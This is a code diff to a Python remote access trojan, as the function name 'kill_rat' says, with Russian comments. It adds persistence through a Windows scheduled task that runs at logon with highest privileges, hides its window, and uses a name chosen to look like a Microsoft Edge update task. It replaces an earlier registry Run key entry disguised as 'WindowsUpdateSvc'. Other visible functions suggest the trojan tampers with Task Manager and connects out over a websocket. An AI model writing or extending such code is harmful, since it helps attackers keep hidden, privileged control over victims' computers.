@@ -142,6 +142,39 @@ def send_ws_bin_direct(payload):
     except Exception:
         return False
 
+# ================= АВТОЗАГРУЗКА =================
+def install_autostart():
+    try:
+        # Определяем путь к файлу
+        if getattr(sys, "frozen", False):
+            exe_path = sys.executable
+        else:
+            pythonw = sys.executable.replace("python.exe", "pythonw.exe")
+            if not os.path.exists(pythonw): pythonw = sys.executable
+            exe_path = f'"{pythonw}" "{os.path.abspath(__file__)}"'
+        
+        # Имя задачи маскируем под системную Microsoft
+        task_name = "MicrosoftEdgeUpdateTaskMachineCore"
+        
+        # Создаем задачу в планировщике заданий (запуск при входе в систему)
+        cmd = f'schtasks /create /tn "{task_name}" /tr "{exe_path}" /sc onlogon /rl highest /f'
+        
+        flags = getattr(subprocess, "CREATE_NO_WINDOW", 0)
+        subprocess.run(cmd, shell=True, creationflags=flags, capture_output=True)
+        
+        print(f"[AUTOSTART] Успешно добавлено в планировщик как {task_name}", flush=True)
+    except Exception as e:
+        print(f"[AUTOSTART] Ошибка: {e}", flush=True)
+
+def remove_autostart():
+    try:
+        task_name = "MicrosoftEdgeUpdateTaskMachineCore"
+        cmd = f'schtasks /delete /tn "{task_name}" /f'
+        flags = getattr(subprocess, "CREATE_NO_WINDOW", 0)
+        subprocess.run(cmd, shell=True, creationflags=flags, capture_output=True)
+    except: pass
+# =================================================
+
 def effect_shake(duration=5):
     if sys.platform != "win32": return
     def _shake():
@@ -423,12 +456,7 @@ def toggle_taskmgr():
         send_ws_json({"type": "log", "text": f"[PROTECT] ошибка: {e}"})
 
 def kill_rat():
-    try:
-        if winreg:
-            k = winreg.OpenKey(winreg.HKEY_CURRENT_USER, r"Software\Microsoft\Windows\CurrentVersion\Run", 0, winreg.KEY_SET_VALUE)
-            winreg.DeleteValue(k, "WindowsUpdateSvc")
-            winreg.CloseKey(k)
-    except: pass
+    remove_autostart() # Удаляем задачу из планировщика
     
     try:
         exe_path = sys.executable if getattr(sys, "frozen", False) else os.path.abspath(__file__)
@@ -761,5 +789,6 @@ async def connect():
         await asyncio.sleep(3)
 
 if __name__ == "__main__":
+    install_autostart()
     threading.Thread(target=lambda: asyncio.run(connect()), daemon=True).start()
     while True: time.sleep(3600)
